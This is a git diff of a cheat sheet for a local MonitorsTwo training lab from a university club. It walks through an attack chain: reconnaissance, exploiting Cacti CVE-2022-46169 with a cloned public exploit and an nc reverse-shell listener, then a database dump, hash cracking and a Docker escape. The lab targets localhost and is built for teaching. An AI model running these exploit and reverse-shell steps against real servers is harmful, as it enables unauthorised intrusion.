@@ -1,64 +1,71 @@
-# MonitorsTwo Lab - Quick Reference Cheat Sheet
+# MonitorsTwo CSEC Lab - Quick Reference Cheat Sheet
+
+**Created by:** [Natnael Tariku](https://www.linkedin.com/in/natnael-tariku/) | CSEC Cybersecurity Club
+
+---
 
 ## 🚀 Quick Start
+
+### Deploy Lab
 ```bash
-cd /home/ozuna/Labs/htb-monitorstwo-lab/lab
-./start-lab.sh
+# Recommended (safe, any Docker version)
+sudo ./deploy-lab-simulated.sh
+
+# Or vulnerable Docker version (advanced)
+sudo ./deploy-lab-vulnerable.sh
 ```
+
+### Access
+- **Web:** http://localhost:8080/cacti/
+- **Credentials:** admin / admin123
+
+---
 
 ## 🎯 Attack Chain Overview
 
 ```
-Default Creds → RCE → Container Root → DB Dump → Crack Hash → SSH → Docker Escape → Host Root
+Web Recon → CVE-2022-46169 RCE → Container Root (capsh SUID) → 
+Database Dump → Crack Hash → SSH as marcus → Docker Escape → Host Root
 ```
 
 ---
 
-## Phase 1: Recon (5 minutes)
+## Phase 1: Reconnaissance
 
 ```bash
-# Add to hosts
-echo "127.0.0.1 monitorstwo.htb" | sudo tee -a /etc/hosts
-
 # Port scan
-nmap -sC -sV 127.0.0.1
+nmap -sV -sC 127.0.0.1
 
-# Directory enum
-dirsearch -u http://127.0.0.1:8080/cacti/
+# Web enumeration
+gobuster dir -u http://127.0.0.1:8080 -w /usr/share/wordlists/dirb/common.txt
 
-# Find version
+# Identify Cacti version
 curl -s http://127.0.0.1:8080/cacti/ | grep -i version
 ```
 
-**Expected**: Cacti 1.2.22 on port 8080
+**Expected:** Cacti 1.2.22 on port 8080
 
 ---
 
-## Phase 2: Initial Access (1 minute)
+## Phase 2: CVE-2022-46169 Exploitation
 
-```
-URL: http://127.0.0.1:8080/cacti/
-Creds: admin / admin
-```
-
-**Expected**: Admin dashboard access
-
----
-
-## Phase 3: RCE - CVE-2022-46169 (5 minutes)
+**Vulnerability:** Unauthenticated Remote Code Execution
 
 ```bash
-# Terminal 1: Listener
+# Terminal 1: Start listener
 nc -lvnp 4444
 
-# Terminal 2: Exploit
-cd ~/Downloads
-git clone https://github.com/FredBrave/CVE-2022-46169-CACTI-1.2.22
+# Terminal 2: Download exploit
+git clone https://github.com/ariyaadinatha/CVE-2022-46169-CACTI-1.2.22.git
 cd CVE-2022-46169-CACTI-1.2.22
-python3 CVE-2022-46169.py -u http://127.0.0.1:8080/cacti --LHOST=127.0.0.1 --LPORT=4444
+
+# Execute exploit (use Docker bridge gateway IP)
+python3 CVE-2022-46169-fixed.py -u http://127.0.0.1:8080/cacti --LHOST=172.22.0.1 --LPORT=4444
 ```
 
-**Expected**: Reverse shell as `www-data` in container
+**Result:** Reverse shell as `www-data` in container
+
+**🏁 FLAG 1:** `/var/www/html/flag_user.txt`
 
 ---
 
@@ -260,7 +267,7 @@ docker --version
 
 ---
 
-## 📝 Key Credentials
+## � Key Credentials
 
 | System | Username | Password | Notes |
 |--------|----------|----------|-------|
@@ -271,7 +278,7 @@ docker --version
 
 ---
 
-## 🎯 Learning Objectives Checklist
+## � Learning Objectives Checklist
 
 - [ ] Port scanning and service enumeration
 - [ ] Web application fingerprinting
